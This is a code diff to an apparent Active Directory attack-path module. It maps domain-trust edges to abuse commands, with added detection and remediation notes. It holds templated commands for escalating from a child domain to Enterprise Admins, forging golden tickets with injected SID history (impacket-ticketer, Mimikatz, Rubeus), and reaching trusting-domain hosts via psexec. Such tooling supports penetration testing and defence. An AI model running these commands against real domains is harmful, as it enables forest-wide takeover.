@@ -647,6 +647,9 @@ function upnSwapWindows(dom, template) {
     `Whisker.exe remove /target:<victim> /deviceid:<device_id>`;
 }
 
+// partnerDomain is where a trust edge starts: its krbtgt key signs the ticket and its accounts log in.
+const partnerDomain = ({ srcKind, srcName }) => srcKind === "Domain" ? stripDomain(srcName).toLowerCase() : "<src_domain>";
+
 export const EDGE_INTEL = {
   GetChanges: {
     category: "ACL Abuse",
@@ -1500,9 +1503,9 @@ export const EDGE_INTEL = {
     category: "Domain Trust",
     mitre: "T1484.002 (Domain Trust Modification / ExtraSids)",
     summary: "Intra-forest parent/child trust. Compromising a child domain allows forging Enterprise Admins (RID 519) ExtraSids into the forest root.",
-    linuxAbuse: ({ dom }) =>
+    linuxAbuse: (ctx) =>
       `# Escalate from child domain to Enterprise Admins in the forest root\n` +
-      `raiseChild.py '${dom}/Administrator:<pass>'`,
+      `raiseChild.py '${partnerDomain(ctx)}/Administrator:<pass>'`,
     windowsAbuse: () =>
       `# Forge an inter-realm Golden Ticket with Enterprise Admins (RID 519) in ExtraSids\n` +
       `kerberos::golden /user:Administrator /domain:<child> /sid:<child_sid> /krbtgt:<child_krbtgt> /sids:<root_sid>-519 /ptt`,
@@ -1515,16 +1518,16 @@ export const EDGE_INTEL = {
     category: "Domain Trust",
     mitre: "T1134.005 (SID-History Injection)",
     summary: "The trusting domain does not filter SIDs from this partner (external trust without quarantine, or a forest trust with TREAT_AS_EXTERNAL). Whoever controls the partner forges a ticket whose SID history carries a privileged SID of the trusting domain (RID 1000 or above across a forest trust).",
-    linuxAbuse: ({ dom }) =>
+    linuxAbuse: (ctx) =>
       `# Forge a ticket carrying a privileged SID from the trusting domain\n` +
-      `impacket-ticketer -domain ${dom} -domain-sid <src_domain_sid> -aesKey <krbtgt_aes> -extra-sid <target_domain_sid>-<rid_ge_1000> <user>\n` +
+      `impacket-ticketer -domain ${partnerDomain(ctx)} -domain-sid <src_domain_sid> -aesKey <krbtgt_aes> -extra-sid <target_domain_sid>-<rid_ge_1000> <user>\n` +
       `# Use it against a host in the trusting domain\n` +
-      `KRB5CCNAME='<user>.ccache' impacket-psexec -k -no-pass '${dom}/<user>@<target_host_fqdn>'`,
+      `KRB5CCNAME='<user>.ccache' impacket-psexec -k -no-pass '${partnerDomain(ctx)}/<user>@<target_host_fqdn>'`,
     windowsAbuse: () =>
       `# Forge a ticket carrying a privileged SID via Mimikatz\n` +
-      `kerberos::golden /user:<user> /domain:<src_domain> /sid:<src_sid> /krbtgt:<trust_or_krbtgt> /sids:<target_sid>-<rid_ge_1000> /ptt\n` +
+      `kerberos::golden /user:<user> /domain:<src_domain> /sid:<src_sid> /krbtgt:<src_krbtgt> /sids:<target_sid>-<rid_ge_1000> /ptt\n` +
       `# Or with Rubeus\n` +
-      `Rubeus.exe golden /aes256:<krbtgt_aes> /user:<user> /id:<user_rid> /domain:<src_domain> /sid:<src_sid> /sids:<target_sid>-<rid_ge_1000> /dc:<src_dc> /nowrap /ptt`,
+      `Rubeus.exe golden /aes256:<krbtgt_aes> /user:<user> /id:<user_rid> /domain:<src_domain> /sid:<src_sid> /sids:<target_sid>-<rid_ge_1000> /dc:<src_dc_fqdn> /nowrap /ptt`,
     opsec: "Cross-trust TGS requests carrying injected SID history values (Event ID 4769 on the trusting DC).",
     remediation: "Enable SID filtering (netdom trust /quarantine:yes for external trusts) and clear TREAT_AS_EXTERNAL / SID history on forest trusts (netdom trust /enablesidhistory:no).",
     references: ["MITRE ATT&CK T1134.005", "BloodHound edge: SpoofSIDHistory"]
@@ -1630,16 +1633,16 @@ export const EDGE_INTEL = {
     category: "Domain Trust",
     mitre: "T1484.002 (Cross-Forest SID Filtering Bypass)",
     summary: "External or forest trust without SID filtering (QUARANTINED_DOMAIN disabled or TREAT_AS_EXTERNAL), enabling ExtraSids injection with RID >= 1000.",
-    linuxAbuse: ({ dom }) =>
+    linuxAbuse: (ctx) =>
       `# Forge a ticket carrying a privileged SID from the trusting domain\n` +
-      `impacket-ticketer -domain ${dom} -domain-sid <src_domain_sid> -aesKey <krbtgt_aes> -extra-sid <target_domain_sid>-<rid_ge_1000> <user>\n` +
+      `impacket-ticketer -domain ${partnerDomain(ctx)} -domain-sid <src_domain_sid> -aesKey <krbtgt_aes> -extra-sid <target_domain_sid>-<rid_ge_1000> <user>\n` +
       `# Use it against a host in the trusting domain\n` +
-      `KRB5CCNAME='<user>.ccache' impacket-psexec -k -no-pass '${dom}/<user>@<target_host_fqdn>'`,
+      `KRB5CCNAME='<user>.ccache' impacket-psexec -k -no-pass '${partnerDomain(ctx)}/<user>@<target_host_fqdn>'`,
     windowsAbuse: () =>
       `# Forge a ticket carrying a privileged SID via Mimikatz\n` +
-      `kerberos::golden /user:<user> /domain:<src_domain> /sid:<src_sid> /krbtgt:<trust_or_krbtgt> /sids:<target_sid>-<rid_ge_1000> /ptt\n` +
+      `kerberos::golden /user:<user> /domain:<src_domain> /sid:<src_sid> /krbtgt:<src_krbtgt> /sids:<target_sid>-<rid_ge_1000> /ptt\n` +
       `# Or with Rubeus\n` +
-      `Rubeus.exe golden /aes256:<krbtgt_aes> /user:<user> /id:<user_rid> /domain:<src_domain> /sid:<src_sid> /sids:<target_sid>-<rid_ge_1000> /dc:<src_dc> /nowrap /ptt`,
+      `Rubeus.exe golden /aes256:<krbtgt_aes> /user:<user> /id:<user_rid> /domain:<src_domain> /sid:<src_sid> /sids:<target_sid>-<rid_ge_1000> /dc:<src_dc_fqdn> /nowrap /ptt`,
     opsec: "Cross-forest TGS requests carrying injected RID >= 1000 SIDHistory values across the trust boundary.",
     remediation: "Disable TREAT_AS_EXTERNAL and SID history on the trust (netdom trust <trusting> /domain:<trusted> /enablesidhistory:no), or turn on quarantine for an external trust (/quarantine:yes).",
     references: ["MITRE ATT&CK T1484.002"]
